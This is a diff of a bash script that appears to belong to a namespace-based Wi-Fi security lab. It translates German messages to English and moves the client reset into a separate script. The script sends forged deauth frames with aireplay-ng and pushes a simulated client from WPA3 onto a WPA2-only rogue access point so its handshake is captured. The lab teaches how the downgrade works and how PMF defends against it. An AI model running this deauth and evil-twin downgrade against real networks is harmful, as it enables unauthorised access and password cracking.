@@ -4,15 +4,15 @@ set -euo pipefail
 source "$(cd "$(dirname "${BASH_SOURCE[0]}")" && pwd)/lib.sh"
 need_root
 
-banner "STAGE 4 — Downgrade-Angriff: Deauth -> Roaming -> WPA2 (Evil Twin)"
+banner "STAGE 4 — Downgrade attack: deauth -> roaming -> WPA2 (evil twin)"
 
 TGT_BSSID=$(mac_in_ns "$NS_TGT" "$IF_TGT")
 ROGUE_BSSID=$(mac_in_ns "$NS_ROGUE" "$IF_ROGUE")
 CLI_MAC=$(mac_in_ns "$NS_CLI" "$IF_CLI")
 
-echo "[*] Ziel-AP (WPA3/Transition): $TGT_BSSID  (Kanal $CH_TARGET)"
-echo "[*] Rogue-AP (nur WPA2)     : $ROGUE_BSSID (Kanal $CH_ROGUE)"
-echo "[*] Client                  : $CLI_MAC"
+echo "[*] Target AP (WPA3/transition): $TGT_BSSID  (channel $CH_TARGET)"
+echo "[*] Rogue AP (WPA2 only)       : $ROGUE_BSSID (channel $CH_ROGUE)"
+echo "[*] Client                     : $CLI_MAC"
 echo
 
 # HINWEIS: Der Client haengt hier per SAE (WPA3), und der Ziel-AP erzwingt PMF
@@ -21,14 +21,14 @@ echo
 # Wir senden sie trotzdem, weil (a) sie fuer die Auswertung als Deauth-Frames
 # auf Kanal 1 im pcap landen und (b) der Kontrast "Deauth wirkungslos gegen SAE"
 # genau der Lerneffekt ist. Das eigentliche Downgrade macht der Roam weiter unten.
-echo "[*] Sende gefaelschte Deauth-Frames an den Client ..."
-echo "    (Erwartung: prallt an der aktiven SAE-Verbindung ab -> PMF schuetzt)"
+echo "[*] Sending forged deauth frames to the client ..."
+echo "    (Expectation: bounces off the active SAE connection -> PMF protects)"
 ip netns exec "$NS_ATK" aireplay-ng --deauth 10 \
     -a "$TGT_BSSID" -c "$CLI_MAC" \
     -D --ignore-negative-one "$IF_MON1" || true
 
 sleep 2
-echo "[*] Client-Status direkt nach Deauth (sollte noch SAE/COMPLETED sein):"
+echo "[*] Client status right after deauth (should still be SAE/COMPLETED):"
 client_status
 echo
 
@@ -55,21 +55,21 @@ echo
 NETID=$(ip netns exec "$NS_CLI" wpa_cli -i "$IF_CLI" list_networks 2>/dev/null \
         | awk 'NR>1 && $2=="'"$SSID"'"{print $1; exit}')
 [[ -n "${NETID:-}" ]] || NETID=0
-echo "[*] Verwende Netzwerk-ID $NETID fuer SSID '$SSID'."
+echo "[*] Using network ID $NETID for SSID '$SSID'."
 
-echo "[*] Frischer Scan, damit der Rogue-BSSID im Cache des Clients steht ..."
+echo "[*] Fresh scan so the rogue BSSID is in the client's cache ..."
 ip netns exec "$NS_CLI" wpa_cli -i "$IF_CLI" scan >/dev/null 2>&1 || true
 sleep 3
 
-echo "[*] Stelle Client-Profil temporaer auf REINES WPA2-PSK + pinne Rogue-BSSID ..."
+echo "[*] Temporarily setting client profile to WPA2-PSK only + pinning rogue BSSID ..."
 ip netns exec "$NS_CLI" wpa_cli -i "$IF_CLI" set_network "$NETID" key_mgmt WPA-PSK >/dev/null 2>&1 || true
 ip netns exec "$NS_CLI" wpa_cli -i "$IF_CLI" set_network "$NETID" ieee80211w 1 >/dev/null 2>&1 || true
 ip netns exec "$NS_CLI" wpa_cli -i "$IF_CLI" set_network "$NETID" bssid "$ROGUE_BSSID" >/dev/null 2>&1 || true
 
-echo "[*] Erzwinge Neu-Assoziation zum Rogue-AP (WPA2) ..."
+echo "[*] Forcing re-association to the rogue AP (WPA2) ..."
 ip netns exec "$NS_CLI" wpa_cli -i "$IF_CLI" reassociate >/dev/null 2>&1 || true
 
-echo "[*] Warte auf (Wieder-)Assoziation am Rogue-BSSID ..."
+echo "[*] Waiting for (re-)association at the rogue BSSID ..."
 for i in $(seq 1 20); do
   state=$(ip netns exec "$NS_CLI" wpa_cli -i "$IF_CLI" status 2>/dev/null | sed -n 's/^wpa_state=//p')
   cur=$(ip netns exec "$NS_CLI" wpa_cli -i "$IF_CLI" status 2>/dev/null | sed -n 's/^bssid=//p')
@@ -81,33 +81,36 @@ for i in $(seq 1 20); do
 done
 
 echo
-echo "[+] Client-Status nach dem Angriff:"
+echo "[+] Client status after the attack:"
 client_status
 echo
 km=$(ip netns exec "$NS_CLI" wpa_cli -i "$IF_CLI" status 2>/dev/null | sed -n 's/^key_mgmt=//p')
 bssid=$(ip netns exec "$NS_CLI" wpa_cli -i "$IF_CLI" status 2>/dev/null | sed -n 's/^bssid=//p')
 # wpa_cli meldet je nach Version "WPA-PSK" ODER "WPA2-PSK" -> beide zaehlen als Erfolg.
 if [[ "$km" == "WPA-PSK" || "$km" == "WPA2-PSK" ]] && [[ "${bssid,,}" == "${ROGUE_BSSID,,}" ]]; then
-  echo "[+] DOWNGRADE VOLLZOGEN: key_mgmt=$km am Rogue-BSSID ($ROGUE_BSSID)."
-  echo "    Vorher SAE (WPA3), jetzt WPA2-PSK -> der WPA2-4-Way-Handshake liegt in $CAP_CH6."
+  echo "[+] DOWNGRADE COMPLETE: key_mgmt=$km at rogue BSSID ($ROGUE_BSSID)."
+  echo "    Previously SAE (WPA3), now WPA2-PSK -> the WPA2 4-way handshake is in $CAP_CH6."
 else
-  echo "[i] key_mgmt=$km, bssid=$bssid — Downgrade nicht bestaetigt."
-  echo "    Pruefe, ob der Rogue-AP laeuft (pgrep -a hostapd) und im Scan sichtbar ist,"
-  echo "    oder nutze Layer-2 (wmediumd) fuer echtes Signal-Roaming."
+  echo "[i] key_mgmt=$km, bssid=$bssid — downgrade not confirmed."
+  echo "    Check whether the rogue AP is running (pgrep -a hostapd) and visible in the scan,"
+  echo "    or use Layer 2 (wmediumd) for real signal-driven roaming."
 fi
 echo
 
 # ----------------------------------------------------------------------------
-# Aufraeumen: Client-Profil wieder auf DUAL (SAE WPA-PSK) stellen und BSSID-Pin
-# loesen, damit der naechste Stage (05_pmf_contrast.sh) sauber bei der Baseline
-# startet. WICHTIG: ohne dieses Zuruecksetzen bliebe der Client reines WPA2.
+# WICHTIG: Der Client bleibt jetzt BEWUSST per reinem WPA2 am Rogue haengen.
+# Das frueher hier stehende Zuruecksetzen auf dual (SAE WPA-PSK) ist in ein
+# eigenes Skript ausgelagert: 04c_reset_dual.sh
+#
+# Grund: So kann direkt danach 04b_deauth_wpa2.sh laufen (Deauth gegen den
+# WPA2-Client OHNE PMF), das genau diese Vorbedingung braucht (Client per WPA2
+# am Rogue). Erst VOR Stage 5 wird mit 04c_reset_dual.sh die duale Baseline
+# wiederhergestellt.
 # ----------------------------------------------------------------------------
-echo "[*] Setze Client-Profil zurueck auf dual (SAE WPA-PSK) und loese BSSID-Pin ..."
-ip netns exec "$NS_CLI" wpa_cli -i "$IF_CLI" set_network "$NETID" key_mgmt SAE WPA-PSK >/dev/null 2>&1 || true
-ip netns exec "$NS_CLI" wpa_cli -i "$IF_CLI" set_network "$NETID" ieee80211w 1 >/dev/null 2>&1 || true
-ip netns exec "$NS_CLI" wpa_cli -i "$IF_CLI" set_network "$NETID" bssid "00:00:00:00:00:00" >/dev/null 2>&1 || true
-ip netns exec "$NS_CLI" wpa_cli -i "$IF_CLI" bssid_ignore clear >/dev/null 2>&1 \
-  || ip netns exec "$NS_CLI" wpa_cli -i "$IF_CLI" blacklist clear >/dev/null 2>&1 || true
+echo "[i] Client now stays connected via WPA2 at the rogue (no auto-reset anymore)."
+echo "    -> Precondition for 04b_deauth_wpa2.sh is now satisfied."
 echo
 
-echo "    Weiter mit: sudo ./05_pmf_contrast.sh   (Verteidigungs-Kontrast)"
+echo "    Optional contrast: sudo ./04b_deauth_wpa2.sh   (deauth against WPA2 without PMF)"
+echo "    Then reset baseline: sudo ./04c_reset_dual.sh"
+echo "    Then defense:        sudo ./05_pmf_contrast.sh"
